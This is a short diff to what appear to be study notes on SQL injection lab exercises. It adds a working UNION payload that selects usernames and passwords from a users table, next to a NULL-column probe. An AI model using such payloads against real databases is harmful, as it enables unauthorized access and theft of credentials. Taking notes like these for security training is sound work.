@@ -25,4 +25,4 @@ setting category to +UNION+SELECT+NULL,NULL--
 '''
 
 ## Other injections
-- wr4hji4br45rmnpuiw5z	-	SQL injection UNION attack, retrieving data from other tables
+- '+UNION+SELECT+username,+password+FROM+users--	-	SQL injection UNION attack, retrieving data from other tables
